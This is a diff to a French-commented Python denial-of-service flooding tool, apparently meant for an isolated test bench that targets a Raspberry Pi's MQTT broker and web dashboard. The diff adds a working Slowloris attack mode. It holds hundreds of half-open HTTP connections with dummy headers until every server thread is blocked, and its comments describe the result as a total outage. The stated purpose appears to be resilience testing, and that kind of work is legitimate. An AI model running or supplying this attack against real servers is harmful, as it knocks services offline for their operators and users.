@@ -83,6 +83,28 @@ def worker_web(target, port, conn_timeout):
             _bump("err")
 
 
+def worker_hold(target, port, conn_timeout):
+    """Slowloris : ouvre une connexion, envoie un DEBUT de requete, puis la MAINTIENT
+    ouverte avec des en-tetes bidon sans jamais la terminer. Chaque connexion immobilise
+    un thread du serveur (ThreadingHTTPServer bloque a lire les en-tetes). A quelques
+    centaines, le serveur n'a plus un seul thread libre -> il ne repond plus DU TOUT
+    (deni de service total : le dashboard devient injoignable). Tres peu de ressources
+    cote attaquant. C'est le vecteur CWE-400 'epuisement de ressources' a son maximum."""
+    host = target.encode()
+    while not _stop.is_set():
+        try:
+            s = socket.create_connection((target, port), timeout=conn_timeout)
+            # ligne de requete complete, PUIS on n'envoie jamais la ligne vide finale
+            s.sendall(b"GET /?x HTTP/1.1\r\nHost: " + host + b"\r\n")
+            _bump("ok")
+            while not _stop.is_set():
+                s.sendall(b"X-a: b\r\n")      # en-tete bidon : la requete reste incomplete
+                time.sleep(8)                 # on garde la socket vivante, thread serveur bloque
+        except OSError:
+            _bump("err")
+            time.sleep(0.2)
+
+
 # -------- gestion de la montee progressive (ramp) -------------------------
 def spawn(nb, make_worker, workers):
     """Demarre nb nouveaux threads workers."""
@@ -101,6 +123,9 @@ def run(args):
     if args.mode in ("web", "both"):
         web_port = args.port if args.port else 5000
         targets.append(lambda: worker_web(args.target, web_port, args.conn_timeout))
+    if args.mode == "hold":
+        hold_port = args.port if args.port else 8000
+        targets.append(lambda: worker_hold(args.target, hold_port, args.conn_timeout))
 
     if not targets:
         print("Mode invalide.", file=sys.stderr)
@@ -136,8 +161,9 @@ def run(args):
 def main():
     p = argparse.ArgumentParser(description="SW1 - Flood DoS (banc de test isole uniquement)")
     p.add_argument("--target", required=True, help="IP du Raspberry Pi cible")
-    p.add_argument("--mode", default="mqtt", choices=["mqtt", "web", "both"],
-                   help="Cible : broker MQTT (1883), serveur web, ou les deux")
+    p.add_argument("--mode", default="mqtt", choices=["mqtt", "web", "both", "hold"],
+                   help="mqtt=broker 1883, web=GET en rafale, both=les deux, "
+                        "hold=slowloris (connexions maintenues -> serveur a terre)")
     p.add_argument("--port", type=int, default=0, help="Port du serveur web (defaut 5000)")
     p.add_argument("--threads", type=int, default=200, help="Nb de threads par cible (mode constant)")
     p.add_argument("--ramp", default="", help="Montee progressive 'debut:fin', ex. 10:300")
